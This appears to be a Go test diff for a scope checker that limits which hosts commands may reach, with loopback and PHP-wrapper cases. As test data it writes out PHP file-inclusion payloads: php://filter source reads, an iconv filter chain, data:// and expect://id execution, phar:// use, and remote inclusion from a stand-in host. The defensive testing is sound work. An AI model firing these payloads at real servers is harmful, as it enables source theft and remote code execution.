@@ -194,3 +194,46 @@ func TestARecordTypeIsNoHost(t *testing.T) {
 		}
 	}
 }
+
+// PHP's own wrappers name no host: a file inclusion is tested with them. What stands inside one is still checked.
+func TestPHPWrappersNameNoHost(t *testing.T) {
+	sc, _ := Parse("127.0.0.1")
+	for _, c := range []string{
+		`curl 'http://127.0.0.1/?page=php://filter/convert.base64-encode/resource=index'`,
+		`curl -H 'Content-Dir: php://filter/convert.iconv.UTF8.CSISO2022KR/resource=php://temp' http://127.0.0.1/x.php`,
+		`curl -G http://127.0.0.1/ --data-urlencode 'page=data://text/plain;base64,PD9waHA=' --data-urlencode 'b=expect://id'`,
+		`python3 -c "u='php://input'; v='phar://uploads/a.jpg/x'"`,
+	} {
+		if err := sc.CheckCommand(c); err != nil {
+			t.Errorf("%s: %v", c, err)
+		}
+	}
+	for _, c := range []string{
+		`curl -H 'Content-Dir: php://filter/resource=http://198.51.100.7/x' http://127.0.0.1/x.php`,
+		`curl http://filter/`, `curl phpx://filter/`, `php -r 'echo file_get_contents("compress.zlib://http://198.51.100.7/a.gz");'`,
+	} {
+		if sc.CheckCommand(c) == nil {
+			t.Errorf("not refused: %s", c)
+		}
+	}
+}
+
+func TestLocalhostIsThisMachine(t *testing.T) {
+	for list, want := range map[string]bool{"127.0.0.1": true, "127.0.0.0/8": true, "127.0.0.1,!localhost": false, "127.0.0.0/8,!127.0.0.1": false, "10.0.0.0/8": false, "::1": false} {
+		if sc, err := Parse(list); err != nil || (sc.CheckURL("http://localhost:4455/x") == nil) != want {
+			t.Errorf("%s: want %v (%v)", list, want, err)
+		}
+	}
+}
+
+func TestLoopback(t *testing.T) {
+	for list, want := range map[string]bool{"127.0.0.1": true, "127.0.0.0/8,::1,localhost": true, "127.0.0.1,10.0.0.5": false, "0.0.0.0/0": false, "localhost,shop.test": false, "*.shop.test": false, "::/0": false, "192.168.1.4": false} {
+		sc, err := Parse(list)
+		if err != nil || sc.Loopback() != want {
+			t.Errorf("%s: %v %v", list, sc.Loopback(), err)
+		}
+	}
+	if (Scope{}).Loopback() {
+		t.Error("an empty scope")
+	}
+}
